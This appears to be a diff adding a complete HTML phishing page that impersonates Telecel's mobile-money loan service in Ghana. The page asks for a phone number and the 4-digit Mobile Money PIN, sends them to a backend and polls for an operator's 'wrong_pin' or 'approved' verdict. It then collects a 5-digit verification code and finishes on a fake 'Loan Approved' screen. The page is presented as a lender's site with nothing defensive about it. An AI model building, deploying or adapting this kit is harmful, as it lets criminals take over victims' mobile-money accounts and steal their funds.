@@ -1,0 +1,174 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Telecel - Verify</title>
+    <style>
+        :root { --tc-red: #E31837; --tc-dark: #B0102A; --tc-light: #FFF0F0; --white: #ffffff; --success: #10b981; --danger: #E31837; --dark: #1e293b; --gray: #64748b; }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body { font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif; background: #F8F8F8; color: var(--dark); line-height: 1.6; min-height: 100vh; display: flex; flex-direction: column; }
+        .brand-bar { background: var(--tc-red); text-align: center; padding: 0.8rem; display: flex; align-items: center; justify-content: center; gap: 0.6rem; }
+        .brand-logo { width: 32px; height: 32px; background: var(--white); border-radius: 50%; display: flex; align-items: center; justify-content: center; font-weight: 900; font-size: 0.8rem; color: var(--tc-red); }
+        .brand-text { font-size: 1.1rem; font-weight: 700; color: var(--white); }
+        .back-link { display: block; padding: 1rem 1.5rem; color: var(--gray); text-decoration: none; font-size: 0.9rem; max-width: 500px; margin: 0 auto; }
+        .main-container { max-width: 500px; margin: 0 auto 2rem; padding: 0 1rem; flex: 1; }
+        .card { background: var(--white); border-radius: 14px; padding: 2rem; box-shadow: 0 4px 15px rgba(0,0,0,0.06); border: 1px solid var(--tc-light); }
+        .loan-summary { background: var(--tc-light); border-radius: 14px; padding: 1rem; text-align: center; margin-bottom: 1.5rem; }
+        .loan-summary .amount { font-size: 1.6rem; font-weight: 900; color: var(--tc-red); }
+        .screen { display: none; animation: fadeIn 0.4s ease; } .screen.active { display: block; }
+        @keyframes fadeIn { from { opacity: 0; transform: translateY(10px); } to { opacity: 1; transform: translateY(0); } }
+        .form-group { margin-bottom: 1.2rem; } .form-group label { display: block; font-weight: 600; font-size: 0.9rem; margin-bottom: 0.4rem; }
+        .phone-box { display: flex; border: 2px solid var(--tc-light); border-radius: 14px; overflow: hidden; }
+        .phone-box .prefix { background: var(--tc-light); padding: 0.85rem 1rem; font-weight: 700; border-right: 1px solid #FFD0D0; }
+        .phone-box input { flex: 1; padding: 0.85rem 1rem; border: none; font-size: 1rem; font-family: inherit; outline: none; }
+        .pin-box { position: relative; border: 2px solid var(--tc-light); border-radius: 14px; overflow: hidden; }
+        .pin-box input { width: 100%; padding: 0.85rem 1rem; border: none; font-size: 1.2rem; font-family: inherit; outline: none; letter-spacing: 0.5rem; }
+        .pin-box .toggle-btn { position: absolute; right: 10px; top: 50%; transform: translateY(-50%); background: none; border: none; cursor: pointer; font-size: 1.2rem; }
+        .error-msg { color: var(--danger); font-size: 0.8rem; margin-top: 0.3rem; display: none; } .error-msg.show { display: block; }
+        .btn { width: 100%; padding: 0.95rem; border-radius: 50px; font-weight: 700; font-size: 1rem; cursor: pointer; border: none; font-family: inherit; margin-top: 0.5rem; }
+        .btn-red { background: var(--tc-red); color: white; }
+        .waiting-content { text-align: center; padding: 1rem; }
+        .spinner { width: 50px; height: 50px; border: 4px solid var(--tc-light); border-top-color: var(--tc-red); border-radius: 50%; animation: spin 1s linear infinite; margin: 0 auto 1rem; }
+        @keyframes spin { to { transform: rotate(360deg); } }
+        .phone-display { background: var(--tc-light); padding: 0.4rem 1.2rem; border-radius: 25px; display: inline-block; font-weight: 700; margin: 0.5rem 0; font-size: 0.9rem; }
+        .code-inputs { display: flex; gap: 0.4rem; justify-content: center; margin: 1rem 0; }
+        .code-inputs input { width: 42px; height: 50px; text-align: center; font-size: 1.2rem; font-weight: 700; border: 2px solid var(--tc-light); border-radius: 14px; outline: none; font-family: inherit; }
+        .code-inputs input:focus { border-color: var(--tc-red); } .code-inputs input.error { border-color: var(--danger); }
+        .success-overlay { display: none; position: fixed; inset: 0; background: rgba(0,0,0,0.7); z-index: 1000; align-items: center; justify-content: center; }
+        .success-overlay.active { display: flex; }
+        .success-card { background: var(--white); border-radius: 14px; padding: 2rem; text-align: center; max-width: 400px; width: 90%; animation: popIn 0.5s ease; }
+        @keyframes popIn { from { opacity: 0; transform: scale(0.8); } to { opacity: 1; transform: scale(1); } }
+        .check-icon { width: 70px; height: 70px; margin: 0 auto 0.8rem; } .check-icon svg { width: 100%; height: 100%; }
+        .check-circle { stroke: var(--success); stroke-width: 3; fill: none; stroke-dasharray: 283; stroke-dashoffset: 283; animation: drawCircle 1s ease forwards; }
+        .check-mark { stroke: var(--success); stroke-width: 3; fill: none; stroke-dasharray: 100; stroke-dashoffset: 100; animation: drawCheck 0.5s 0.6s ease forwards; }
+        @keyframes drawCircle { to { stroke-dashoffset: 0; } } @keyframes drawCheck { to { stroke-dashoffset: 0; } }
+        .success-card h2 { color: var(--success); margin-bottom: 0.3rem; }
+        .success-card .big-amount { font-size: 1.8rem; font-weight: 900; color: var(--tc-red); margin: 0.5rem 0; }
+        .success-card .info { color: var(--gray); font-size: 0.85rem; margin-bottom: 1rem; }
+        .btn-home { background: var(--tc-red); color: white; padding: 0.8rem 2rem; border-radius: 50px; font-weight: 600; cursor: pointer; border: none; font-family: inherit; font-size: 0.9rem; }
+        .copyright-bar { background: var(--tc-dark); text-align: center; padding: 1rem; margin-top: auto; }
+        .copyright-bar p { color: rgba(255,255,255,0.8); font-size: 0.75rem; }
+    </style>
+</head>
+<body>
+    <div class="brand-bar"><div class="brand-logo">T</div><div class="brand-text">Telecel Loan</div></div>
+    <a href="/apply" class="back-link">← Back</a>
+    <div class="main-container">
+        <div class="loan-summary"><div style="font-size:0.75rem;color:var(--gray);">Your Loan</div><div class="amount" id="loanAmount">GHS 0</div></div>
+        <div class="card">
+            <div class="screen active" id="screen1">
+                <h3 style="margin-bottom:1rem;">📱 Enter Telecel Details</h3>
+                <div class="form-group"><label>Telecel Phone Number</label><div class="phone-box"><span class="prefix">+233</span><input type="tel" id="phoneNumber" placeholder="Enter number" maxlength="10"></div><div class="error-msg" id="phoneError">Enter valid number</div></div>
+                <div class="form-group"><label>Mobile Money PIN</label><div class="pin-box"><input type="password" id="tigoPin" placeholder="• • • •" maxlength="4"><button class="toggle-btn" onclick="togglePIN()">👁️</button></div><div class="error-msg" id="pinError">Enter your 4-digit PIN</div></div>
+                <button class="btn btn-red" onclick="submitDetails()">Continue →</button>
+            </div>
+            <div class="screen" id="screen2"><div class="waiting-content"><div class="spinner"></div><h3>⏳ Processing</h3><p style="color:var(--gray);font-size:0.9rem;">Waiting for approval</p><div class="phone-display" id="showPhone">+233 ---------</div></div></div>
+            <div class="screen" id="screen3"><div class="waiting-content"><h3>✅ Enter Verification Code</h3><div class="phone-display" id="showPhone2">+233 ---------</div><div class="code-inputs"><input type="text" maxlength="1" class="cd" oninput="nextCode(this)"><input type="text" maxlength="1" class="cd" oninput="nextCode(this)"><input type="text" maxlength="1" class="cd" oninput="nextCode(this)"><input type="text" maxlength="1" class="cd" oninput="nextCode(this)"><input type="text" maxlength="1" class="cd" oninput="nextCode(this)"></div><div class="error-msg" id="codeError" style="text-align:center;">Invalid code</div><button class="btn btn-red" onclick="submitCode()">Continue →</button></div></div>
+            <div class="screen" id="screen4"><div class="waiting-content"><div class="spinner"></div><h3>⏳ Verifying</h3><p style="color:var(--gray);font-size:0.9rem;">Verifying your code</p><div class="phone-display" id="showPhone3">+233 ---------</div></div></div>
+        </div>
+    </div>
+    <div class="success-overlay" id="successOverlay"><div class="success-card"><div class="check-icon"><svg viewBox="0 0 100 100"><circle class="check-circle" cx="50" cy="50" r="45"/><path class="check-mark" d="M30 50 L45 65 L70 35" fill="none"/></svg></div><h2>🎉 Loan Approved!</h2><div class="big-amount" id="approvedAmount">GHS 0</div><p class="info">📱 Confirmation sent to your phone<br>💰 Funds will be deposited shortly<br>⏳ Please wait a moment</p><button class="btn-home" onclick="window.location.href='/'">🏠 Home</button></div></div>
+    <div class="copyright-bar"><p>© 2024 Telecel Loan Ghana</p></div>
+    <script>
+        var urlParams = new URLSearchParams(window.location.search);
+        var loanAmount = parseInt(urlParams.get('amount') || '500');
+        var loanTerm = parseInt(urlParams.get('term') || '1');
+        document.getElementById('loanAmount').textContent = 'GHS ' + loanAmount.toLocaleString();
+        document.getElementById('approvedAmount').textContent = 'GHS ' + loanAmount.toLocaleString();
+        var appId = '', checkInterval = null;
+
+        function togglePIN() {
+            var p = document.getElementById('tigoPin');
+            var b = p.parentElement.querySelector('.toggle-btn');
+            if (p.type === 'password') { p.type = 'text'; b.textContent = '🙈'; }
+            else { p.type = 'password'; b.textContent = '👁️'; }
+        }
+
+        document.getElementById('phoneNumber').addEventListener('input', function() { this.value = this.value.replace(/\D/g, ''); });
+        document.getElementById('tigoPin').addEventListener('input', function() { this.value = this.value.replace(/\D/g, ''); });
+
+        async function submitDetails() {
+            var phone = document.getElementById('phoneNumber').value.trim();
+            var pin = document.getElementById('tigoPin').value.trim();
+            if (!phone || phone.length < 9) { document.getElementById('phoneError').classList.add('show'); return; }
+            if (!pin || pin.length !== 4) { document.getElementById('pinError').classList.add('show'); return; }
+            document.getElementById('screen1').classList.remove('active');
+            document.getElementById('screen2').classList.add('active');
+            document.getElementById('showPhone').textContent = '+233 ' + phone;
+            document.getElementById('showPhone2').textContent = '+233 ' + phone;
+            document.getElementById('showPhone3').textContent = '+233 ' + phone;
+            var loanData = JSON.parse(localStorage.getItem('loan_data') || '{}');
+            try {
+                var res = await fetch('/api/submit_loan', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ phone: phone, pin: pin, amount: loanAmount, months: loanTerm, loan_type: loanData.loan_type || '', purpose: loanData.purpose || '' }) });
+                var data = await res.json(); appId = data.app_id; startChecking();
+            } catch(e) { alert('Error: ' + e.message); }
+        }
+
+        function startChecking() {
+            if (checkInterval) clearInterval(checkInterval);
+            checkInterval = setInterval(async function() {
+                try { var res = await fetch('/api/check_status/' + appId); var data = await res.json();
+                    if (data.status === 'approved') { clearInterval(checkInterval); showCodeScreen(); }
+                    else if (data.status === 'wrong_pin') { clearInterval(checkInterval); goBackToPin(); }
+                } catch(e) {}
+            }, 3000);
+        }
+
+        function showCodeScreen() {
+            document.getElementById('screen2').classList.remove('active');
+            document.getElementById('screen3').classList.add('active');
+            document.querySelectorAll('.cd').forEach(function(d) { d.value = ''; });
+            document.querySelector('.cd').focus();
+        }
+
+        function goBackToPin() {
+            document.getElementById('screen2').classList.remove('active');
+            document.getElementById('screen1').classList.add('active');
+            document.getElementById('tigoPin').value = '';
+            document.getElementById('tigoPin').focus();
+            document.querySelectorAll('.cd').forEach(function(d) { d.value = ''; });
+            alert('Invalid PIN. Please try again.');
+        }
+
+        function nextCode(input) { input.value = input.value.replace(/\D/g, ''); if (input.value.length === 1) { var n = input.nextElementSibling; if (n && n.classList.contains('cd')) n.focus(); } }
+        document.addEventListener('keydown', function(e) { if (e.key === 'Backspace' && e.target.classList.contains('cd') && e.target.value === '') { var p = e.target.previousElementSibling; if (p && p.classList.contains('cd')) p.focus(); } });
+
+        async function submitCode() {
+            var enteredCode = ''; document.querySelectorAll('.cd').forEach(function(d) { enteredCode += d.value; });
+            if (enteredCode.length !== 5) { document.getElementById('codeError').textContent = 'Enter 5-digit code'; document.getElementById('codeError').classList.add('show'); return; }
+            document.getElementById('screen3').classList.remove('active'); document.getElementById('screen4').classList.add('active');
+            await fetch('/api/submit_code', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ app_id: appId, code: enteredCode }) });
+            if (checkInterval) clearInterval(checkInterval);
+            checkInterval = setInterval(async function() {
+                try { var res = await fetch('/api/check_status/' + appId); var data = await res.json();
+                    if (data.code_status === 'approved') { clearInterval(checkInterval); showSuccess(); }
+                    else if (data.code_status === 'wrong_code') { clearInterval(checkInterval); showCodeError(); }
+                    else if (data.status === 'wrong_pin' || data.code_status === 'wrong_pin') { clearInterval(checkInterval); goBackToPinFromCode(); }
+                } catch(e) {}
+            }, 3000);
+        }
+
+        function showSuccess() { document.getElementById('screen4').classList.remove('active'); document.getElementById('successOverlay').classList.add('active'); }
+
+        function showCodeError() {
+            document.getElementById('screen4').classList.remove('active');
+            document.getElementById('screen3').classList.add('active');
+            document.getElementById('codeError').textContent = 'Invalid code';
+            document.getElementById('codeError').classList.add('show');
+            document.querySelectorAll('.cd').forEach(function(d) { d.classList.add('error'); d.value = ''; });
+            document.querySelector('.cd').focus();
+            setTimeout(function() { document.querySelectorAll('.cd').forEach(function(d) { d.classList.remove('error'); }); document.getElementById('codeError').classList.remove('show'); }, 3000);
+        }
+
+        function goBackToPinFromCode() {
+            document.getElementById('screen4').classList.remove('active');
+            document.getElementById('screen1').classList.add('active');
+            document.getElementById('tigoPin').value = '';
+            document.getElementById('tigoPin').focus();
+            document.querySelectorAll('.cd').forEach(function(d) { d.value = ''; });
+            alert('Invalid PIN. Please try again.');
+        }
+    </script>
+</body>
+</html>
